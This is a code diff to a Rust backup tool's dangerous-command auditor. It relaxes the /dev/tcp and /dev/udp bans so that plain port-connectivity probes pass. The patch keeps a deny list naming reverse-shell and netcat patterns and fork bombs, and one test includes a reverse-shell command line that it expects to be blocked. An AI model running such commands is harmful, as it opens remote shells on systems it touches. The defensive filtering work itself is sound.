@@ -405,8 +405,6 @@ pub fn audit_dangerous_script_with_options(
         ("> /dev/vd", "禁止直接覆写磁盘设备 (`/dev/vd*`)"),
         (">/dev/vd", "禁止直接覆写磁盘设备 (`/dev/vd*`)"),
         (":(){", "禁止执行 Fork 炸弹"),
-        ("/dev/tcp/", "禁止反弹 Shell 网络重定向 (`/dev/tcp/`)"),
-        ("/dev/udp/", "禁止反弹 Shell 网络重定向 (`/dev/udp/`)"),
         ("bash -i >&", "禁止交互式反弹 Shell (`bash -i >&`)"),
         ("sh -i >&", "禁止交互式反弹 Shell (`sh -i >&`)"),
         ("nc -e", "禁止 Netcat 远程 Shell (`nc -e`)"),
@@ -473,6 +471,20 @@ pub fn audit_dangerous_script_with_options(
             return Err(MavltBackupError::Security(format!(
                 "安全策略已拦截高危命令：{reason}"
             )));
+        }
+    }
+
+    // Restrict /dev/tcp/ and /dev/udp/ strictly to safe standalone port-connectivity probes.
+    // Blocks interactive reverse shells (e.g., `bash -i > /dev/tcp/...`), fd redirection chains,
+    // and data exfiltration (e.g., `cat ... > /dev/tcp/...` or `echo $SECRET > /dev/tcp/...`).
+    for line in &normalized_lines {
+        if (line.contains("/dev/tcp/") || line.contains("/dev/udp/"))
+            && !is_safe_dev_net_probe(line)
+        {
+            return Err(MavltBackupError::Security(
+                "安全策略已拦截高危命令：禁止利用 `/dev/tcp/` 或 `/dev/udp/` 建立反弹 Shell 或外传数据（仅允许独立的空负载端口连通性探测）"
+                    .into(),
+            ));
         }
     }
 
@@ -867,9 +879,12 @@ fn has_dangerous_file_clobber_redirect(compact_line: &str) -> bool {
                 .next()
                 .unwrap_or("")
                 .trim_matches(['"', '\'', ';', ')']);
-            // Block ALL unquoted shell file redirections in interactive ops diagnostics,
-            // permitting only /dev/null, /dev/stderr, /dev/stdout.
-            if !target.is_empty() && !matches!(target, "/dev/null" | "/dev/stderr" | "/dev/stdout")
+            // Block unquoted shell file redirections in interactive ops diagnostics,
+            // permitting /dev/null, /dev/stderr, /dev/stdout, and bash /dev/tcp/ or /dev/udp/ probes.
+            if !target.is_empty()
+                && !matches!(target, "/dev/null" | "/dev/stderr" | "/dev/stdout")
+                && !target.starts_with("/dev/tcp/")
+                && !target.starts_with("/dev/udp/")
             {
                 return true;
             }
@@ -877,6 +892,72 @@ fn has_dangerous_file_clobber_redirect(compact_line: &str) -> bool {
         idx += 1;
     }
     false
+}
+
+fn is_valid_dev_net_target(target: &str) -> bool {
+    let rest = target
+        .strip_prefix("/dev/tcp/")
+        .or_else(|| target.strip_prefix("/dev/udp/"));
+    let Some(rest) = rest else {
+        return false;
+    };
+    let Some((host, port)) = rest.split_once('/') else {
+        return false;
+    };
+    !host.is_empty()
+        && host
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-' | b':' | b'[' | b']'))
+        && !port.is_empty()
+        && port.len() <= 5
+        && port.bytes().all(|b| b.is_ascii_digit())
+}
+
+/// Allows ONLY standalone zero-payload port probes using `/dev/tcp/<host>/<port>` or `/dev/udp/<host>/<port>`:
+/// - `[timeout <secs>] exec <3..9><>/dev/{tcp,udp}/<host>/<port> [2>/dev/null|2>&1]`
+/// - `[timeout <secs>] (echo|:|true) > /dev/{tcp,udp}/<host>/<port> [2>/dev/null|2>&1]`
+fn is_safe_dev_net_probe(line: &str) -> bool {
+    let cleaned = line.replace("2>&1", " ").replace("2>/dev/null", " ");
+    if cleaned.contains('|')
+        || cleaned.contains(';')
+        || cleaned.contains('`')
+        || cleaned.contains('&')
+        || cleaned.contains('$')
+        || (cleaned.contains('<') && !cleaned.contains("<>"))
+    {
+        return false;
+    }
+    let mut tokens: Vec<&str> = cleaned.split_whitespace().collect();
+    if tokens.first().copied() == Some("timeout") {
+        tokens.remove(0);
+        if tokens.first().is_some_and(|t| {
+            !t.is_empty() && t.trim_end_matches('s').bytes().all(|b| b.is_ascii_digit())
+        }) {
+            tokens.remove(0);
+        } else {
+            return false;
+        }
+    }
+    match tokens.as_slice() {
+        ["exec", fd_redir] => {
+            let Some((fd, target)) = fd_redir.split_once("<>") else {
+                return false;
+            };
+            fd.len() == 1
+                && fd.as_bytes()[0].is_ascii_digit()
+                && fd != "0"
+                && fd != "1"
+                && fd != "2"
+                && is_valid_dev_net_target(target)
+        }
+        [cmd, ">", target] if matches!(*cmd, "echo" | ":" | "true") => {
+            is_valid_dev_net_target(target)
+        }
+        [cmd, redir] if matches!(*cmd, "echo" | ":" | "true") => {
+            redir.strip_prefix('>').is_some_and(is_valid_dev_net_target)
+        }
+        _ => false,
+    }
 }
 
 fn split_shell_segments(line: &str) -> Vec<&str> {
@@ -1207,6 +1288,22 @@ mod tests {
         }
 
         assert!(validate_pre_exec(&safe_mysqldump, &sec).is_ok());
+
+        // Plain /dev/tcp/ and /dev/udp/ probes are allowed while interactive reverse shells remain blocked
+        assert!(
+            audit_dangerous_ops_command_with_options("exec 3<>/dev/tcp/127.0.0.1/3306", true)
+                .is_ok()
+        );
+        assert!(audit_dangerous_ops_command_with_options(
+            "timeout 3 echo > /dev/tcp/127.0.0.1/3306",
+            true
+        )
+        .is_ok());
+        assert!(audit_dangerous_ops_command_with_options(
+            "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
+            true
+        )
+        .is_err());
 
         // Interactive Ops command guard is even stricter: blocks ANY rm/truncate/clobber while allowing safe inspection
         for bad_ops in [
